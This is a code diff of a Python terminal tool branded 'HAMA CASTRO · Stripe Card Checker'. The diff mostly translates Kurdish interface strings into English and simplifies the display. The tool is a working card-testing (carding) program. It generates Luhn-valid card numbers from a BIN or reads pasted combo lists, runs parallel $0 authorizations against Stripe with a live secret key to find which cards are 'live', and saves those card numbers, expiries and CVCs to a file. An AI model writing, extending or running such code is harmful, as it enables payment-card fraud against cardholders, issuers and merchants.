@@ -1,13 +1,18 @@
 #!/usr/bin/env python3
 """
 HAMA CASTRO · Stripe Card Checker
-Pure terminal build: no HTML, no templates, no web server.
-Mobile-friendly: responsive logo and table.
+Pure terminal build. Mobile-safe input, no HTML, no web server.
+
+- BIN -> Luhn-valid card generation (random future expiry, correct CVC length)
+- Local Luhn pre-filter so invalid numbers never reach the API
+- Stripe SetupIntent verification = real $0 issuer authorization
+- Interactive key gate, validated against Stripe before anything runs
 """
 from __future__ import annotations
 
 import argparse
 import csv
+import getpass
 import json
 import os
 import random
@@ -21,14 +26,12 @@ from datetime import date, datetime
 import stripe
 from rich import box
 from rich.align import Align
-from rich.console import Console, Group
-from rich.live import Live
+from rich.console import Console
 from rich.panel import Panel
-from rich.prompt import Confirm, IntPrompt, Prompt
 from rich.table import Table
 from rich.text import Text
 
-try:  # stripe >= 8 keeps the old alias, newer builds moved it
+try:
     from stripe import error as serr
 except ImportError:  # pragma: no cover
     from stripe import _error as serr
@@ -36,39 +39,13 @@ except ImportError:  # pragma: no cover
 stripe.max_network_retries = 1
 console = Console()
 
-WIDE = 92  # minimum width for the full table
-
-# --------------------------------------------------------------------------
-# Branding
-# --------------------------------------------------------------------------
 LOGO = [
-    "█   █  ███  █   █  ███    ████  ███  ████ █████ ████   ███ ",
-    "█   █ █   █ ██ ██ █   █  █     █   █ █      █   █   █ █   █",
-    "█████ █████ █ █ █ █████  █     █████  ███    █  ████  █   █",
-    "█   █ █   █ █   █ █   █  █     █   █     █    █  █  █  █   █",
-    "█   █ █   █ █   █ █   █   ████ █   █ ████    █  █   █  ███ ",
+    "+----------------------------+",
+    "|   H A M A   C A S T R O    |",
+    "|   stripe card checker      |",
+    "+----------------------------+",
 ]
-LOGO_COLORS = ["#c4b5fd", "#a78bfa", "#8b5cf6", "#7c3aed", "#6d28d9"]
-
-COMPACT_LOGO = [
-    "▛▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▜",
-    "▌ H A M A   C A S T R O",
-    "▌ stripe card checker",
-    "▙▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▄▟",
-]
-
-
-def render_logo() -> Text:
-    art = Text()
-    if console.width >= 64:
-        for line, color in zip(LOGO, LOGO_COLORS):
-            art.append(line + "\n", style=f"bold {color}")
-    else:
-        for i, line in enumerate(COMPACT_LOGO):
-            color = LOGO_COLORS[min(i + 1, len(LOGO_COLORS) - 1)]
-            art.append(line + "\n", style=f"bold {color}")
-    return art
-
+LOGO_COLORS = ["#7c3aed", "#a78bfa", "#8b5cf6", "#7c3aed"]
 
 # --------------------------------------------------------------------------
 # BIN database — add your own: prefix -> meta
@@ -90,6 +67,35 @@ BIN_DB: dict[str, dict] = {
 
 DEFAULT_LENGTH = {"amex": 15, "diners": 14}
 DEFAULT_CVV = {"amex": 4}
+
+# --------------------------------------------------------------------------
+# Plain input helpers (reliable on mobile terminals)
+# --------------------------------------------------------------------------
+def ask(label: str, default: str = "") -> str:
+    suffix = f" [{default}]" if default else ""
+    try:
+        raw = input(f"{label}{suffix}: ").strip()
+    except EOFError:
+        return default
+    return raw or default
+
+
+def ask_choice(label: str, options: list[str], default: str) -> str:
+    joined = "/".join(options)
+    while True:
+        value = ask(f"{label} ({joined})", default).lower()
+        if value in options:
+            return value
+        print(f"  enter one of: {joined}")
+
+
+def ask_int(label: str, default: int, low: int, high: int) -> int:
+    while True:
+        value = ask(label, str(default))
+        if value.isdigit() and low <= int(value) <= high:
+            return int(value)
+        print(f"  enter a number {low}-{high}")
+
 
 # --------------------------------------------------------------------------
 # Luhn
@@ -181,14 +187,14 @@ def generate_cards(bin_prefix: str, count: int,
                    fixed_expiry: str | None = None) -> list[dict]:
     prefix = re.sub(r"\D", "", bin_prefix)
     if len(prefix) < 4:
-        raise ValueError("BIN دەبێت لانیکەم 4 ژمارە بێت")
+        raise ValueError("BIN must be at least 4 digits")
 
     meta = bin_lookup(prefix)
     brand = meta["brand"] if meta else infer_brand(prefix)
     length = (meta or {}).get("length") or DEFAULT_LENGTH.get(brand, 16)
     cvv_len = (meta or {}).get("cvv") or DEFAULT_CVV.get(brand, 3)
     if length <= len(prefix):
-        raise ValueError(f"BIN زۆر درێژە بۆ کارتی {length} ژمارەیی")
+        raise ValueError(f"BIN too long for a {length}-digit {brand} card")
 
     fixed = parse_fixed_expiry(fixed_expiry)
     cards = []
@@ -276,16 +282,16 @@ def classify(exc: Exception) -> tuple[str, str]:
             return "PROCESSING_ERROR", msg
         return "DECLINED", msg
     if isinstance(exc, serr.RateLimitError):
-        return "RATE_LIMIT", "زۆر داواکاری — هێزی هاوکات کەم بکە"
+        return "RATE_LIMIT", "too many requests — lower the worker count"
     if isinstance(exc, serr.AuthenticationError):
-        return "BAD_KEY", "کلیل ڕەتکرایەوە"
+        return "BAD_KEY", "key rejected"
     if isinstance(exc, (serr.APIConnectionError, TimeoutError)):
-        return "NET_ERROR", "پەیوەندی بە Stripe نەکرا"
+        return "NET_ERROR", "cannot reach Stripe"
     return "UNKNOWN", f"{type(exc).__name__}: {exc}"
 
 
 # --------------------------------------------------------------------------
-# Verification  (no timeout kwarg — stripe >= 17 rejects it)
+# Verification
 # --------------------------------------------------------------------------
 def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
     started = time.perf_counter()
@@ -306,7 +312,7 @@ def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
 
     if not luhn_valid(number):
         result["status"] = "INVALID"
-        result["message"] = "Luhn هەڵە (بێ داواکاری)"
+        result["message"] = "failed Luhn check (no API call)"
         return result
 
     payload = {
@@ -332,7 +338,7 @@ def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
                 type="card", card=payload, api_key=api_key,
             )
             result["status"] = "LIVE"
-            result["message"] = f"attach · {pm.card.brand} {pm.card.funding}"
+            result["message"] = f"attached · {pm.card.brand} {pm.card.funding}"
             result["ref"] = pm.id
     except Exception as exc:  # noqa: BLE001
         result["status"], result["message"] = classify(exc)
@@ -342,155 +348,82 @@ def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
 
 
 # --------------------------------------------------------------------------
-# Terminal rendering (responsive)
+# Output
 # --------------------------------------------------------------------------
 def show_banner() -> None:
-    console.print(Align.center(render_logo()))
-    console.print(Align.center(
-        Text("STRIPE CARD CHECKER · private build", style="dim #6d28d9")))
-    console.print()
+    art = Text()
+    for line, color in zip(LOGO, LOGO_COLORS):
+        art.append(line + "\n", style=f"bold {color}")
+    console.print(Align.center(art))
+    console.print(Align.center(Text("STRIPE CARD CHECKER · private build",
+                                   style="dim #6d28d9")))
+    print()
 
 
 def show_bin_table() -> None:
     table = Table(box=box.SIMPLE, show_header=True, header_style="bold #6d28d9",
                   pad_edge=False)
     table.add_column("BIN", style="#a78bfa", no_wrap=True)
-    table.add_column("بانک", no_wrap=True)
-    if console.width >= 60:
-        table.add_column("براند", no_wrap=True)
-        table.add_column("وڵات", no_wrap=True)
+    table.add_column("bank", no_wrap=True)
+    table.add_column("brand", no_wrap=True)
+    table.add_column("country", no_wrap=True)
     for prefix, meta in BIN_DB.items():
-        row = [prefix, meta["bank"]]
-        if console.width >= 60:
-            row += [meta["brand"].upper(), meta["country"]]
-        table.add_row(*row)
-    console.print(Panel(table, title="[#8b5cf6]BIN ـەکانی ئامادە[/]",
+        table.add_row(prefix, meta["bank"], meta["brand"].upper(), meta["country"])
+    console.print(Panel(table, title="[#8b5cf6]preset BINs[/]",
                         border_style="#4c1d95", box=box.ROUNDED))
 
 
-def visible_rows() -> int:
-    return max(6, console.height - 14)
+def print_result(index: int, total: int, res: dict) -> None:
+    style = STATUS_STYLE.get(res["status"], "white")
+    line = Text()
+    line.append(f"[{index}/{total}] ", style="dim")
+    line.append(spaced(res["number"]), style="bold #dbe4f0")
+    line.append(f' {res["exp"]} {res["cvc"]} ', style="dim")
+    line.append(STATUS_LABEL.get(res["status"], res["status"]), style=style)
+    line.append(f' {res["latency_ms"]}ms', style="dim")
+    console.print(line)
+
+    if res["message"]:
+        width = max(20, console.width - 4)
+        console.print(Text("    " + res["message"][:width], style="#6f7d90"))
 
 
-def build_view(rows: list[dict], counts: Counter, total: int, elapsed: float,
-               cfg: dict) -> Group:
-    wide = console.width >= WIDE
-
-    head = Text()
-    head.append("BIN ", style="dim")
-    head.append(cfg.get("bin") or "کۆمبۆ", style="bold #a78bfa")
-    head.append("  w", style="dim")
-    head.append(str(cfg["workers"]), style="#a78bfa")
-    head.append("  ", style="dim")
-    head.append(f"{len(rows)}/{total}", style="bold #e7eef8")
-
-    table = Table(box=box.SIMPLE_HEAD, expand=True, pad_edge=False,
-                  header_style="bold #556070", show_edge=False)
-
-    if wide:
-        for name, justify, width in (
-            ("#", "right", 4), ("کارت", "left", 21), ("EXP", "left", 6),
-            ("CVC", "left", 5), ("براند", "left", 8), ("بانک", "left", 16),
-            ("وڵات", "left", 5), ("دۆخ", "left", 15), ("وەڵام", "left", 34),
-            ("ms", "right", 6),
-        ):
-            table.add_column(name, justify=justify, width=width, no_wrap=True)
-    else:
-        table.add_column("#", justify="right", width=3, no_wrap=True)
-        table.add_column("کارت", width=19, no_wrap=True)
-        table.add_column("دۆخ / وەڵام", no_wrap=True, overflow="ellipsis")
-
-    limit = visible_rows()
-    start_index = max(0, len(rows) - limit)
-    for offset, res in enumerate(rows[start_index:], start=start_index + 1):
-        style = STATUS_STYLE.get(res["status"], "white")
-        label = STATUS_LABEL.get(res["status"], res["status"])
-
-        if wide:
-            table.add_row(
-                Text(str(offset), style="dim"),
-                Text(spaced(res["number"]), style="bold #dbe4f0"),
-                Text(res["exp"], style="dim"),
-                Text(res["cvc"], style="dim"),
-                Text((res["brand"] or "").upper(), style="#8ea2b8"),
-                Text(res["bank"] or "—", style="#8ea2b8"),
-                Text(res["country"] or "—", style="#8ea2b8"),
-                Text(label, style=style),
-                Text((res["message"] or "")[:34], style="#6f7d90"),
-                Text(f'{res["latency_ms"]}', style="dim"),
-            )
-        else:
-            cell = Text()
-            cell.append(label, style=style)
-            cell.append("\n" + (res["message"] or "")[:26], style="#6f7d90")
-            table.add_row(
-                Text(str(offset), style="dim"),
-                Text(spaced(res["number"]), style="bold #dbe4f0"),
-                cell,
-            )
-
-    live = counts["LIVE"] + counts["3DS"]
-    declined = sum(counts[s] for s in
-                   ("DECLINED", "INSUFFICIENT_FUNDS", "DO_NOT_HONOR",
-                    "CCV_MISMATCH", "PROCESSING_ERROR", "RATE_LIMIT"))
-    stats = Text()
-    stats.append(" live ", style="dim")
-    stats.append(str(live), style="bold #22c55e")
-    stats.append("  decl ", style="dim")
-    stats.append(str(declined), style="#f97316")
-    stats.append("  inv ", style="dim")
-    stats.append(str(counts["INVALID"] + counts["EXPIRED"]), style="#ef4444")
-    if console.width >= 50:
-        stats.append("  rate ", style="dim")
-        stats.append(f"{len(rows) / elapsed:.1f}/s" if elapsed else "—",
-                     style="#8b5cf6")
-
-    return Group(head, table, stats)
-
-
-def run_job(cards: list[dict], api_key: str, mode: str, workers: int,
-            cfg: dict) -> list[dict]:
+def run_job(cards: list[dict], api_key: str, mode: str, workers: int) -> list[dict]:
     results: list[dict] = []
-    counts: Counter = Counter()
-    started = time.perf_counter()
+    total = len(cards)
+    done = 0
 
-    with Live(console=console, refresh_per_second=6, vertical_overflow="visible",
-              transient=False) as live:
-        with ThreadPoolExecutor(max_workers=workers) as pool:
-            futures = [pool.submit(check_card, c, api_key, mode) for c in cards]
-            for future in as_completed(futures):
-                try:
-                    res = future.result()
-                except Exception as exc:  # noqa: BLE001
-                    res = {"number": "—", "exp": "—", "cvc": "—", "brand": "",
-                           "bank": "", "country": "", "status": "UNKNOWN",
-                           "message": str(exc), "latency_ms": 0}
-                results.append(res)
-                counts[res["status"]] += 1
-                live.update(build_view(results, counts, len(cards),
-                                       time.perf_counter() - started, cfg))
-        live.update(build_view(results, counts, len(cards),
-                               time.perf_counter() - started, cfg))
+    with ThreadPoolExecutor(max_workers=workers) as pool:
+        futures = [pool.submit(check_card, c, api_key, mode) for c in cards]
+        for future in as_completed(futures):
+            try:
+                res = future.result()
+            except Exception as exc:  # noqa: BLE001
+                res = {"number": "—", "exp": "—", "cvc": "—", "brand": "",
+                       "bank": "", "country": "", "status": "UNKNOWN",
+                       "message": str(exc), "latency_ms": 0}
+            done += 1
+            results.append(res)
+            print_result(done, total, res)
 
     return results
 
 
 def show_summary(results: list[dict], elapsed: float) -> None:
     counts = Counter(r["status"] for r in results)
-    live_count = counts["LIVE"] + counts["3DS"]
     declined = sum(counts[s] for s in
                    ("DECLINED", "INSUFFICIENT_FUNDS", "DO_NOT_HONOR",
                     "CCV_MISMATCH", "PROCESSING_ERROR", "RATE_LIMIT"))
 
     body = Text()
-    body.append(f"کۆی گشتی   {len(results)}\n", style="#c3cddb")
-    body.append(f"live       {live_count}\n", style="bold #22c55e")
+    body.append(f"total      {len(results)}\n", style="#c3cddb")
+    body.append(f"live       {counts['LIVE'] + counts['3DS']}\n", style="bold #22c55e")
     body.append(f"declined   {declined}\n", style="#f97316")
     body.append(f"invalid    {counts['INVALID'] + counts['EXPIRED']}\n", style="#ef4444")
-    body.append(f"کات        {elapsed:.1f}s\n", style="dim")
-    body.append(f"خێرایی     {len(results) / elapsed:.1f} کارت/چرکە" if elapsed else "",
-                style="dim")
-    console.print(Panel(body, title="[#8b5cf6]کورتەی ئەنجام[/]",
+    body.append(f"elapsed    {elapsed:.1f}s\n", style="dim")
+    if elapsed:
+        body.append(f"rate       {len(results) / elapsed:.1f} cards/s", style="dim")
+    console.print(Panel(body, title="[#8b5cf6]summary[/]",
                         border_style="#4c1d95", box=box.ROUNDED))
 
 
@@ -499,93 +432,66 @@ def show_summary(results: list[dict], elapsed: float) -> None:
 # --------------------------------------------------------------------------
 def key_gate() -> str:
     while True:
-        key = Prompt.ask(
-            "  [bold #a78bfa]Stripe secret key[/] [dim](sk_live_… / sk_test_…)[/]",
-            password=True, console=console,
-        ).strip()
+        try:
+            key = getpass.getpass("Stripe secret key (sk_live_… / sk_test_…): ").strip()
+        except EOFError:
+            key = ""
 
+        if not key:
+            print("  key required")
+            continue
         if not key.startswith(("sk_", "rk_")):
-            console.print("  [#ef4444]کلیل دەبێت بە sk_ یان rk_ دەست پێ بکات[/]")
+            print("  key must start with sk_ or rk_")
             continue
 
+        print("  validating key…")
         try:
-            with console.status("[#a78bfa]کلیل دەپشکنرێت…[/]", spinner="dots"):
-                stripe.Balance.retrieve(api_key=key)
+            stripe.Balance.retrieve(api_key=key)
         except serr.AuthenticationError:
-            console.print("  [#ef4444]کلیلەکە هەڵەیە یان هەڵوەشێنراوە[/]")
+            print("  key is invalid or revoked")
             continue
         except serr.APIConnectionError:
-            console.print("  [#ef4444]پەیوەندی بە Stripe نەکرا[/]")
+            print("  cannot reach Stripe")
             continue
         except serr.InvalidRequestError as exc:
             if "permission" not in str(exc).lower():
-                console.print(f"  [#ef4444]{exc}[/]")
+                print(f"  {exc}")
                 continue
         except Exception as exc:  # noqa: BLE001
-            console.print(f"  [#ef4444]{type(exc).__name__}: {exc}[/]")
+            print(f"  {type(exc).__name__}: {exc}")
             continue
 
-        console.print(f"  [#22c55e]✓ کلیل پەسەندکرا[/] [dim]({'LIVE' if '_live_' in key else 'TEST'})[/]\n")
+        mode = "LIVE" if "_live_" in key else "TEST"
+        console.print(f"  [#22c55e]✓ key accepted[/] [dim]({mode})[/]\n")
         return key
 
 
 # --------------------------------------------------------------------------
-# Config prompts
+# Prompts
 # --------------------------------------------------------------------------
 def ask_bin() -> str:
     show_bin_table()
     while True:
-        raw = Prompt.ask("  BIN [dim](0 = بینینەوە)[/]", default="414720",
-                         console=console).strip()
+        raw = ask("BIN (0 = show presets again)", "414720")
         if raw == "0":
             show_bin_table()
             continue
         if re.fullmatch(r"\d{4,12}", raw):
             return raw
-        console.print("  [#ef4444]BIN دەبێت 4–12 ژمارە بێت[/]")
-
-
-def ask_count() -> int:
-    while True:
-        value = IntPrompt.ask("  ژمارەی کارت", default=10, console=console)
-        if 1 <= value <= 500:
-            return value
-        console.print("  [#ef4444]لە نێوان 1 و 500 بێت[/]")
-
-
-def ask_workers() -> int:
-    while True:
-        value = IntPrompt.ask("  هێزی هاوکات", default=5, console=console)
-        if 1 <= value <= 20:
-            return value
-        console.print("  [#ef4444]لە نێوان 1 و 20 بێت[/]")
-
-
-def ask_mode() -> str:
-    return Prompt.ask("  شێواز", choices=["setup", "pm"], default="setup",
-                      console=console)
-
-
-def ask_expiry() -> tuple[str, str | None]:
-    mode = Prompt.ask("  بەسەرهات", choices=["random", "fixed"], default="random",
-                      console=console)
-    if mode == "fixed":
-        fixed = Prompt.ask("  بەروار (MM/YY)", default="12/29", console=console)
-        return mode, fixed
-    return mode, None
+        print("  BIN must be 4-12 digits")
 
 
 def ask_combos() -> list[dict]:
-    console.print("  [dim]هەر دێڕێک: number|MM|YY|CVC — دێڕی بەتاڵ بۆ کۆتایی[/]")
+    print("  one combo per line: number|MM|YY|CVC — empty line to finish")
     lines: list[str] = []
     while True:
-        line = Prompt.ask("  >", default="", console=console)
-        if not line.strip():
+        line = ask(">")
+        if not line:
             break
         lines.append(line)
     cards = parse_combos("\n".join(lines))
     if not cards:
-        raise ValueError("هیچ کۆمبۆیەکی ڕاست نەخوێندرایەوە")
+        raise ValueError("no valid combo found")
     return cards
 
 
@@ -593,8 +499,7 @@ def ask_combos() -> list[dict]:
 # Save
 # --------------------------------------------------------------------------
 def save_results(results: list[dict]) -> None:
-    choice = Prompt.ask("  پاشەکەوتکردن", choices=["csv", "json", "no"],
-                        default="no", console=console)
+    choice = ask_choice("  save results", ["csv", "json", "no"], "no")
     if choice == "no":
         return
 
@@ -614,19 +519,19 @@ def save_results(results: list[dict]) -> None:
         with open(path, "w", encoding="utf-8") as fh:
             json.dump(results, fh, ensure_ascii=False, indent=2)
 
-    console.print(f"  [#22c55e]✓ پاشەکەوتکرا:[/] {path}\n")
+    console.print(f"  [#22c55e]✓ saved:[/] {path}\n")
 
 
 def save_live_only(results: list[dict]) -> None:
     live = [r for r in results if r["status"] in LIVE_STATUSES]
     if not live:
-        console.print("  [dim]هیچ کارتێکی live نەبوو[/]\n")
+        print("  no live cards")
         return
     path = f"hama-castro-live-{datetime.now():%Y%m%d-%H%M%S}.txt"
     with open(path, "w", encoding="utf-8") as fh:
         for r in live:
             fh.write(f'{r["number"]}|{r["exp"]}|{r["cvc"]}\n')
-    console.print(f"  [#22c55e]✓ {len(live)} کارتی live پاشەکەوتکرا:[/] {path}\n")
+    console.print(f"  [#22c55e]✓ {len(live)} live card(s) saved:[/] {path}\n")
 
 
 # --------------------------------------------------------------------------
@@ -634,21 +539,21 @@ def save_live_only(results: list[dict]) -> None:
 # --------------------------------------------------------------------------
 def interactive_session(api_key: str) -> None:
     while True:
+        print()
         console.print(Panel(
             Text.from_markup(
-                "[#a78bfa]1[/] دروستکردن بە BIN\n"
-                "[#a78bfa]2[/] لکاندنی کۆمبۆی ئامادە\n"
-                "[#a78bfa]3[/] گۆڕینی کلیل\n"
-                "[#a78bfa]0[/] دەرچوون"
+                "[#a78bfa]1[/] generate from BIN\n"
+                "[#a78bfa]2[/] paste combo list\n"
+                "[#a78bfa]3[/] change key\n"
+                "[#a78bfa]0[/] exit"
             ),
-            title="[#8b5cf6]مێنیو[/]", border_style="#4c1d95", box=box.ROUNDED,
+            title="[#8b5cf6]menu[/]", border_style="#4c1d95", box=box.ROUNDED,
         ))
 
-        choice = Prompt.ask("  هەڵبژاردە", choices=["0", "1", "2", "3"],
-                            default="1", console=console)
+        choice = ask_choice("choice", ["0", "1", "2", "3"], "1")
 
         if choice == "0":
-            console.print("\n  [#8b5cf6]HAMA CASTRO[/] · بەخێربێیتەوە\n")
+            console.print("\n  [#8b5cf6]HAMA CASTRO[/] · bye\n")
             return
         if choice == "3":
             api_key = key_gate()
@@ -656,25 +561,26 @@ def interactive_session(api_key: str) -> None:
         try:
             if choice == "2":
                 cards = ask_combos()
-                cfg = {"bin": None, "mode": ask_mode()}
+                mode = ask_choice("mode (setup = real $0 auth)", ["setup", "pm"], "setup")
             else:
                 bin_prefix = ask_bin()
-                count = ask_count()
-                expiry_mode, fixed = ask_expiry()
-                cfg = {"bin": bin_prefix, "mode": ask_mode()}
+                count = ask_int("how many cards", 10, 1, 500)
+                expiry_mode = ask_choice("expiry", ["random", "fixed"], "random")
+                fixed = ask("expiry date MM/YY", "12/29") if expiry_mode == "fixed" else None
                 cards = generate_cards(bin_prefix, count, expiry_mode, fixed)
+                mode = ask_choice("mode (setup = real $0 auth)", ["setup", "pm"], "setup")
         except ValueError as exc:
-            console.print(f"  [#ef4444]{exc}[/]\n")
+            print(f"  {exc}")
             continue
 
-        cfg["workers"] = ask_workers()
-        console.print()
+        workers = ask_int("parallel workers", 5, 1, 20)
+        print()
 
         started = time.perf_counter()
-        results = run_job(cards, api_key, cfg["mode"], cfg["workers"], cfg)
+        results = run_job(cards, api_key, mode, workers)
         elapsed = time.perf_counter() - started
 
-        console.print()
+        print()
         show_summary(results, elapsed)
         save_live_only(results)
         save_results(results)
@@ -688,12 +594,10 @@ def cli_session(args: argparse.Namespace) -> int:
     if args.combo:
         with open(args.combo, encoding="utf-8") as fh:
             cards = parse_combos(fh.read())
-        cfg = {"bin": None, "mode": args.mode, "workers": args.workers}
     else:
         cards = generate_cards(args.bin, args.count,
                                "fixed" if args.fixed_expiry else "random",
                                args.fixed_expiry)
-        cfg = {"bin": args.bin, "mode": args.mode, "workers": args.workers}
 
     if args.json:
         with ThreadPoolExecutor(max_workers=args.workers) as pool:
@@ -702,11 +606,11 @@ def cli_session(args: argparse.Namespace) -> int:
                 print(json.dumps(future.result(), ensure_ascii=False))
         return 0
 
-    console.print()
+    print()
     started = time.perf_counter()
-    results = run_job(cards, api_key, args.mode, args.workers, cfg)
+    results = run_job(cards, api_key, args.mode, args.workers)
     elapsed = time.perf_counter() - started
-    console.print()
+    print()
     show_summary(results, elapsed)
     save_live_only(results)
     return 0
@@ -737,7 +641,7 @@ def main() -> int:
         interactive_session(api_key)
         return 0
     except (KeyboardInterrupt, EOFError):
-        console.print("\n  [dim]هەڵوەشێنرا[/]\n")
+        print("\n  cancelled\n")
         return 130
 
 
